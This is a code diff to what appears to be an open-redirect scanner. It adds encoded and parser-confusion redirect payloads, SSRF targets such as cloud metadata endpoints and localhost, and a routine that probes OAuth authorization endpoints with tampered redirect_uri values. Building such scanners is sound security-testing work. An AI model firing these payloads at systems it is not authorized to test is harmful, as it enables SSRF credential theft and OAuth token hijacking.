@@ -90,7 +90,27 @@ REDIRECT_PAYLOADS = [
     # ── Fragment-based ───────────────────────────
     (f"#{_REDIR_DOMAIN}", "fragment"),
     (f"https://target.com#{_REDIR_DOMAIN}", "fragment_full"),
-]
+    # ── Double / triple URL encoding chains ───────
+    (f"%252f%252f{_REDIR_DOMAIN}/", "double_encoded_slashes2"),
+    (f"%25252f%25252f{_REDIR_DOMAIN}/", "triple_encoded_slashes"),
+    (f"https%253A%252F%252F{_REDIR_DOMAIN}/", "double_encoded_full"),
+
+    # ── URL parser differential payloads ─────────
+    (f"https://{_REDIR_DOMAIN}%23@target.com/", "hash_at_confusion"),
+    (f"https://target.com\\@{_REDIR_DOMAIN}/", "backslash_at_confusion"),
+    (f"https://{_REDIR_DOMAIN}%00@target.com/", "null_at_confusion"),
+    (f"https://target.com%252f%252f{_REDIR_DOMAIN}/", "double_slash_inject"),
+
+    # ── SSRF-via-redirect chains (internal IPs) ────
+    ("http://169.254.169.254/latest/meta-data/", "ssrf_aws_metadata"),
+    ("http://metadata.google.internal/computeMetadata/v1/", "ssrf_gcp_metadata"),
+    ("http://127.0.0.1:80/", "ssrf_localhost"),
+    ("http://[::1]/", "ssrf_ipv6_localhost"),
+    ("http://0.0.0.0/", "ssrf_all_interfaces"),
+
+    # ── Relative path tricks ──────────────────
+    (f"//{_REDIR_DOMAIN}/../path", "relative_path_bypass"),
+    (f".{_REDIR_DOMAIN}", "dot_prefix_bypass"),]
 
 
 class OpenRedirectScanner:
@@ -129,6 +149,10 @@ class OpenRedirectScanner:
         # Header-based redirect tests
         hdr_results = await self._test_header_redirect(url, session)
         results.extend(hdr_results)
+
+        # OAuth redirect_uri parameter tests
+        oauth_results = await self._test_oauth_redirect(url, session)
+        results.extend(oauth_results)
 
         if results:
             logger.info(f"[REDIRECT] Found {len(results)} open redirects on {url[:60]}")
@@ -331,3 +355,64 @@ class OpenRedirectScanner:
             return raw.decode("utf-8", errors="replace")
         except Exception:
             return ""
+
+    # ── OAuth redirect_uri manipulation ───────────────────
+
+    async def _test_oauth_redirect(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[RedirectResult]:
+        """Test for open redirect in OAuth-style redirect_uri parameters.
+
+        Probes common OAuth endpoints with manipulated redirect_uri values
+        including path traversal, fragment injection, and scheme changes.
+        """
+        results: List[RedirectResult] = []
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        oauth_paths = [
+            "/oauth/authorize", "/authorize", "/auth", "/login",
+            "/oauth2/authorize", "/connect/authorize",
+            "/api/oauth/authorize", "/oauth/callback",
+        ]
+
+        redirect_uri_payloads = [
+            f"https://{_REDIR_DOMAIN}/callback",
+            f"{base}/callback/../../../{_REDIR_DOMAIN}",
+            f"{base}@{_REDIR_DOMAIN}/callback",
+            f"{base}/callback#{_REDIR_DOMAIN}",
+            f"{base}/callback%23@{_REDIR_DOMAIN}",
+            f"http://{parsed.netloc}/callback",  # scheme downgrade
+        ]
+
+        for path in oauth_paths:
+            test_base = f"{base}{path}"
+            for redir_payload in redirect_uri_payloads:
+                async with self._semaphore:
+                    try:
+                        test_url = f"{test_base}?redirect_uri={quote(redir_payload, safe='')}&response_type=code&client_id=test"
+                        async with session.get(
+                            test_url, ssl=False,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout),
+                            allow_redirects=False,
+                        ) as resp:
+                            if resp.status in (301, 302, 303, 307, 308):
+                                location = resp.headers.get("Location", "")
+                                if _REDIR_DOMAIN in location or self._is_external_redirect(url, location):
+                                    results.append(RedirectResult(
+                                        url=test_url,
+                                        parameter="redirect_uri",
+                                        vulnerable=True,
+                                        redirect_type="oauth_redirect_uri",
+                                        payload_used=redir_payload,
+                                        final_url=location,
+                                        confidence=0.90,
+                                        severity="high",
+                                    ))
+                                    return results  # One OAuth redirect is enough
+                    except Exception as _exc:
+                        logger.debug(f"Suppressed Exception: {_exc}")
+                        continue
+
+        return results
+
